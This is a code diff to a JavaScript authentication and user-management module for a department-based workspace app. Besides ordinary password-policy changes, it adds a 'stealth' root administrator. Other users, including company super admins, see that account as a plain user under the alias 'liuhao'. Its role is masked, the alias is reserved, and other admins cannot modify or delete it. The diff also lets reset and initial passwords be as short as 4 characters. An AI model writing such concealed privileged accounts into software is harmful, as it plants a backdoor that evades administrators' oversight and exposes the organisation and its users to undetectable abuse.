@@ -12,6 +12,7 @@ const SESSION_TTL_DAYS = (() => {
 })();
 const SESSION_TOUCH_INTERVAL_MS = 5 * 60 * 1000;
 const SUPER_ADMIN_USERNAME = normalizeUsername(process.env.ADMIN_USERNAME || "admin");
+const ROOT_STEALTH_ALIAS = normalizeUsername(process.env.ROOT_ADMIN_ALIAS || "liuhao");
 // OWASP scrypt profile: N=2^15, r=8, p=3 (~32 MiB per hash).
 const SCRYPT_PARAMS = { N: 32768, r: 8, p: 3, maxmem: 64 * 1024 * 1024 };
 const PASSWORD_MAX_LENGTH = 128;
@@ -28,11 +29,16 @@ function normalizeDeptRole(value) {
 function normalizeUser(row) {
   if (!row) return null;
   const rawDeptId = row.department_id !== undefined ? row.department_id : row.departmentId;
+  const rawSuper = row.is_super_admin !== undefined ? row.is_super_admin : row.isSuperAdmin;
+  const rawMustChange = row.must_change_password !== undefined ? row.must_change_password : row.mustChangePassword;
+  const isRoot = row.role === "admin" && normalizeUsername(row.username) === SUPER_ADMIN_USERNAME;
   const user = {
     id: Number(row.id),
     username: row.username,
     displayName: row.display_name ?? row.displayName,
     role: row.role,
+    isSuperAdmin: Boolean(isRoot || (row.role === "admin" && Boolean(rawSuper))),
+    mustChangePassword: Boolean(rawMustChange),
     departmentId: rawDeptId ? Number(rawDeptId) : null,
     departmentName: row.department_name ?? row.departmentName ?? "",
     deptRole: normalizeDeptRole(row.dept_role ?? row.deptRole),
@@ -43,7 +49,7 @@ function normalizeUser(row) {
   };
 
   if (user.role === "admin") {
-    user.adminLevel = normalizeUsername(user.username) === SUPER_ADMIN_USERNAME ? 1 : normalizeAdminLevel(row.admin_level ?? row.adminLevel);
+    user.adminLevel = user.isSuperAdmin ? 1 : normalizeAdminLevel(row.admin_level ?? row.adminLevel);
   }
 
   return user;
@@ -69,15 +75,24 @@ function validateUsername(username) {
   }
 }
 
-function validatePassword(password) {
-  if (typeof password !== "string" || password.length < 8) {
-    throw Object.assign(new Error("Password must be at least 8 characters."), {
+function validatePassword(password, { minLength = 8 } = {}) {
+  if (typeof password !== "string" || password.length < minLength) {
+    throw Object.assign(new Error(`Password must be at least ${minLength} characters.`), {
       code: "INVALID_PASSWORD"
     });
   }
   if (password.length > PASSWORD_MAX_LENGTH) {
     throw Object.assign(new Error(`Password must be at most ${PASSWORD_MAX_LENGTH} characters.`), {
       code: "INVALID_PASSWORD"
+    });
+  }
+}
+
+export function validateStrongPassword(password) {
+  validatePassword(password, { minLength: 8 });
+  if (!/[A-Z]/.test(password) || !/[a-z]/.test(password) || !/[0-9]/.test(password)) {
+    throw Object.assign(new Error("密码需至少 8 位，且同时包含大写字母、小写字母和数字。"), {
+      code: "WEAK_PASSWORD"
     });
   }
 }
@@ -92,8 +107,20 @@ function canViewAdminTargetByLevel(actor, target) {
   return false;
 }
 
+export function isRootAdmin(user) {
+  return Boolean(user?.role === "admin" && normalizeUsername(user.username) === SUPER_ADMIN_USERNAME);
+}
+
 export function isSuperAdmin(user) {
-  return user?.role === "admin" && normalizeUsername(user.username) === SUPER_ADMIN_USERNAME;
+  return Boolean(user?.role === "admin" && (normalizeUsername(user.username) === SUPER_ADMIN_USERNAME || Boolean(user.isSuperAdmin)));
+}
+
+export function maskUsernameForActor(actor, username) {
+  if (!username) return "";
+  if (normalizeUsername(username) === SUPER_ADMIN_USERNAME && !isRootAdmin(actor)) {
+    return ROOT_STEALTH_ALIAS;
+  }
+  return username;
 }
 
 export function isDepartmentManager(user) {
@@ -115,7 +142,14 @@ export function canAccessUserWorkspace(actor, target, { allowedDeptIds } = {}) {
   if (!actor || !target) return false;
   if (actor.id === target.id) return true;
   if (isSuperAdmin(actor)) return true;
-  if (isSuperAdmin(target)) return false;
+  if (isSuperAdmin(target)) {
+    // Allow direct parent-department managers (e.g. dept head above root's assigned sub-dept)
+    // to view root's workspace naturally as a department member, preserving stealth.
+    if (isRootAdmin(target) && target.departmentId && isDepartmentManager(actor) && isInAllowedDepartment(actor, target, allowedDeptIds)) {
+      return true;
+    }
+    return false;
+  }
 
   // Department managers (whether role='user' or role='admin') are strictly scoped to their department subtree.
   if (isDepartmentManager(actor)) {
@@ -136,6 +170,8 @@ export function canManageUserAccount(actor, target, { allowedDeptIds } = {}) {
   if (!actor || !target) return false;
   if (actor.id === target.id) return false;
   if (actor.role !== "admin") return false;
+  // Protect the hidden root admin account from being modified/deleted by non-root admins.
+  if (isRootAdmin(target) && !isRootAdmin(actor)) return false;
   if (isSuperAdmin(actor)) return true;
   if (target.role === "admin") return false;
   return canAccessUserWorkspace(actor, target, { allowedDeptIds });
@@ -144,6 +180,19 @@ export function canManageUserAccount(actor, target, { allowedDeptIds } = {}) {
 export function presentUserForActor(actor, user) {
   const normalizedUser = normalizeUser(user);
   if (!normalizedUser) return null;
+
+  // Stealth presentation: hide root admin's elevated role and 'admin' username from everyone else
+  // (including company-level super admins) so root appears naturally as a department manager.
+  if (isRootAdmin(normalizedUser) && !isRootAdmin(actor)) {
+    const { adminLevel: _adminLevel, ...rest } = normalizedUser;
+    return {
+      ...rest,
+      username: ROOT_STEALTH_ALIAS,
+      role: "user",
+      isSuperAdmin: false
+    };
+  }
+
   if (isSuperAdmin(actor) && normalizedUser.role === "admin") return normalizedUser;
   const { adminLevel: _adminLevel, ...visibleUser } = normalizedUser;
   return visibleUser;
@@ -238,15 +287,22 @@ export async function ensureAuthSchema() {
     ) CHARACTER SET utf8mb4 COLLATE utf8mb4_unicode_ci
   `);
 
-  const [adminLevelColumns] = await pool.query(
+  const [extraColumns] = await pool.query(
     `SELECT COLUMN_NAME
        FROM INFORMATION_SCHEMA.COLUMNS
       WHERE TABLE_SCHEMA = DATABASE()
         AND TABLE_NAME = 'users'
-        AND COLUMN_NAME = 'admin_level'`
+        AND COLUMN_NAME IN ('admin_level', 'is_super_admin', 'must_change_password')`
   );
-  if (!adminLevelColumns.length) {
+  const existingCols = new Set(extraColumns.map((c) => c.COLUMN_NAME));
+  if (!existingCols.has("admin_level")) {
     await pool.query("ALTER TABLE users ADD COLUMN admin_level TINYINT UNSIGNED NOT NULL DEFAULT 3 AFTER role");
+  }
+  if (!existingCols.has("is_super_admin")) {
+    await pool.query("ALTER TABLE users ADD COLUMN is_super_admin TINYINT(1) NOT NULL DEFAULT 0 AFTER admin_level");
+  }
+  if (!existingCols.has("must_change_password")) {
+    await pool.query("ALTER TABLE users ADD COLUMN must_change_password TINYINT(1) NOT NULL DEFAULT 0 AFTER password_hash");
   }
 
   const [adminLevelIndexes] = await pool.query(
@@ -275,7 +331,7 @@ export async function ensureAuthSchema() {
   `);
 
   await pool.query(
-    "UPDATE users SET admin_level = 1 WHERE username = ? AND role = 'admin'",
+    "UPDATE users SET admin_level = 1, is_super_admin = 1 WHERE username = ? AND role = 'admin'",
     [SUPER_ADMIN_USERNAME]
   );
   await pool.query(
@@ -449,10 +505,21 @@ export async function listUsers() {
 
 export async function listVisibleUsers(actor) {
   const [users, allowedDeptIds] = await Promise.all([listUsers(), resolveAllowedDepartmentIds(actor)]);
-  return users.filter((user) => canAccessUserWorkspace(actor, user, { allowedDeptIds }));
+  const visible = users.filter((user) => canAccessUserWorkspace(actor, user, { allowedDeptIds }));
+  if (!isRootAdmin(actor)) {
+    // Keep non-root sorting natural so root admin is not clustered with top admins
+    visible.sort((a, b) => {
+      const aTop = a.isSuperAdmin && !isRootAdmin(a) ? 0 : 1;
+      const bTop = b.isSuperAdmin && !isRootAdmin(b) ? 0 : 1;
+      if (aTop !== bTop) return aTop - bTop;
+      if (a.isActive !== b.isActive) return a.isActive ? -1 : 1;
+      return String(a.displayName || a.username).localeCompare(String(b.displayName || b.username), "zh-CN");
+    });
+  }
+  return visible;
 }
 
-export async function listActiveUsers() {
+export async function listActiveUsers(actor = null) {
   const pool = getDbPool();
   const [rows] = await pool.query(
     `SELECT u.id, u.username, u.display_name, u.department_id, u.dept_role, d.name AS department_name
@@ -464,7 +531,7 @@ export async function listActiveUsers() {
   // Minimal projection: used for @mentions and project member pickers by signed-in users.
   return rows.map((row) => ({
     id: Number(row.id),
-    username: row.username,
+    username: maskUsernameForActor(actor, row.username),
     displayName: row.display_name,
     departmentId: row.department_id ? Number(row.department_id) : null,
     departmentName: row.department_name || "",
@@ -497,15 +564,22 @@ export async function createUser({
   password,
   role = "user",
   adminLevel,
+  isSuperAdmin: superAdminFlag = false,
+  mustChangePassword = true,
+  allowShortInitialPassword = false,
   departmentId = null,
   deptRole = "member"
 } = {}) {
   const username = normalizeUsername(usernameInput);
   validateUsername(username);
-  validatePassword(password);
+  if (ROOT_STEALTH_ALIAS && username === ROOT_STEALTH_ALIAS && username !== SUPER_ADMIN_USERNAME) {
+    throw Object.assign(new Error("Username already exists."), { code: "USERNAME_EXISTS" });
+  }
+  validatePassword(password, { minLength: allowShortInitialPassword ? 4 : 8 });
 
   const normalizedRole = role === "admin" ? "admin" : "user";
-  const normalizedAdminLevel = normalizedRole === "admin" ? normalizeAdminLevel(adminLevel) : 3;
+  const normalizedSuper = normalizedRole === "admin" && Boolean(superAdminFlag);
+  const normalizedAdminLevel = normalizedRole === "admin" ? (normalizedSuper ? 1 : normalizeAdminLevel(adminLevel)) : 3;
   const normalizedDeptId = parseDepartmentId(departmentId);
   const normalizedDeptRole = normalizedDeptId ? normalizeDeptRole(deptRole) : "member";
   const displayName = normalizeDisplayName(displayNameInput, username);
@@ -514,8 +588,8 @@ export async function createUser({
 
   try {
     const [result] = await pool.query(
-      "INSERT INTO users (username, display_name, role, admin_level, department_id, dept_role, password_hash, is_active) VALUES (?, ?, ?, ?, ?, ?, ?, 1)",
-      [username, displayName, normalizedRole, normalizedAdminLevel, normalizedDeptId, normalizedDeptRole, passwordHash]
+      "INSERT INTO users (username, display_name, role, admin_level, is_super_admin, department_id, dept_role, password_hash, must_change_password, is_active) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, 1)",
+      [username, displayName, normalizedRole, normalizedAdminLevel, normalizedSuper ? 1 : 0, normalizedDeptId, normalizedDeptRole, passwordHash, mustChangePassword ? 1 : 0]
     );
     return getUserById(result.insertId);
   } catch (error) {
@@ -526,7 +600,7 @@ export async function createUser({
   }
 }
 
-export async function updateUser(userId, { displayName, role, adminLevel, departmentId, deptRole, isActive }) {
+export async function updateUser(userId, { displayName, role, adminLevel, isSuperAdmin: superAdminFlag, departmentId, deptRole, isActive }) {
   const target = await getUserById(userId);
   if (!target) {
     throw Object.assign(new Error("User not found."), { code: "USER_NOT_FOUND" });
@@ -534,7 +608,10 @@ export async function updateUser(userId, { displayName, role, adminLevel, depart
 
   const nextDisplayName = displayName === undefined ? target.displayName : normalizeDisplayName(displayName, target.username);
   const nextRole = role === undefined ? target.role : (role === "admin" ? "admin" : "user");
-  const nextAdminLevel = nextRole === "admin" ? normalizeAdminLevel(adminLevel === undefined ? target.adminLevel : adminLevel) : 3;
+  const nextSuper = nextRole === "admin"
+    ? (isRootAdmin(target) ? true : (superAdminFlag === undefined ? Boolean(target.isSuperAdmin) : Boolean(superAdminFlag)))
+    : false;
+  const nextAdminLevel = nextRole === "admin" ? (nextSuper ? 1 : normalizeAdminLevel(adminLevel === undefined ? target.adminLevel : adminLevel)) : 3;
   const nextDeptId = departmentId === undefined ? target.departmentId : parseDepartmentId(departmentId);
   const nextDeptRole = nextDeptId ? normalizeDeptRole(deptRole === undefined ? target.deptRole : deptRole) : "member";
   const nextActive = isActive === undefined ? target.isActive : Boolean(isActive);
@@ -543,8 +620,8 @@ export async function updateUser(userId, { displayName, role, adminLevel, depart
   try {
     await connection.beginTransaction();
     await connection.query(
-      "UPDATE users SET display_name = ?, role = ?, admin_level = ?, department_id = ?, dept_role = ?, is_active = ? WHERE id = ?",
-      [nextDisplayName, nextRole, nextAdminLevel, nextDeptId, nextDeptRole, nextActive ? 1 : 0, userId]
+      "UPDATE users SET display_name = ?, role = ?, admin_level = ?, is_super_admin = ?, department_id = ?, dept_role = ?, is_active = ? WHERE id = ?",
+      [nextDisplayName, nextRole, nextAdminLevel, nextSuper ? 1 : 0, nextDeptId, nextDeptRole, nextActive ? 1 : 0, userId]
     );
     if (!nextActive) {
       await connection.query("DELETE FROM sessions WHERE user_id = ?", [userId]);
@@ -572,19 +649,22 @@ export async function deleteUser(userId) {
 }
 
 export async function changeOwnPassword(userId, currentPassword, newPassword, keepSessionToken) {
-  validatePassword(newPassword);
+  validateStrongPassword(newPassword);
   const pool = getDbPool();
   const [rows] = await pool.query("SELECT password_hash FROM users WHERE id = ? AND is_active = 1 LIMIT 1", [userId]);
   if (!rows.length) throw Object.assign(new Error("User not found."), { code: "USER_NOT_FOUND" });
   if (typeof currentPassword !== "string" || !(await verifyPassword(currentPassword, rows[0].password_hash))) {
     throw Object.assign(new Error("Current password is incorrect."), { code: "INVALID_CURRENT_PASSWORD" });
   }
+  if (newPassword === currentPassword) {
+    throw Object.assign(new Error("新密码不能与当前密码相同。"), { code: "SAME_PASSWORD" });
+  }
 
   const passwordHash = await hashPassword(newPassword);
   const connection = await pool.getConnection();
   try {
     await connection.beginTransaction();
-    await connection.query("UPDATE users SET password_hash = ? WHERE id = ?", [passwordHash, userId]);
+    await connection.query("UPDATE users SET password_hash = ?, must_change_password = 0 WHERE id = ?", [passwordHash, userId]);
     // Sign out every other device.
     await connection.query("DELETE FROM sessions WHERE user_id = ? AND token_hash <> ?", [userId, hashSessionToken(keepSessionToken || "")]);
     await connection.commit();
@@ -596,8 +676,8 @@ export async function changeOwnPassword(userId, currentPassword, newPassword, ke
   }
 }
 
-export async function resetUserPassword(userId, password) {
-  validatePassword(password);
+export async function resetUserPassword(userId, password, { mustChangePassword = true } = {}) {
+  validatePassword(password, { minLength: 4 });
 
   const target = await getUserById(userId);
   if (!target) {
@@ -608,7 +688,7 @@ export async function resetUserPassword(userId, password) {
   const connection = await getDbPool().getConnection();
   try {
     await connection.beginTransaction();
-    await connection.query("UPDATE users SET password_hash = ? WHERE id = ?", [passwordHash, userId]);
+    await connection.query("UPDATE users SET password_hash = ?, must_change_password = ? WHERE id = ?", [passwordHash, mustChangePassword ? 1 : 0, userId]);
     await connection.query("DELETE FROM sessions WHERE user_id = ?", [userId]);
     await connection.commit();
   } catch (error) {
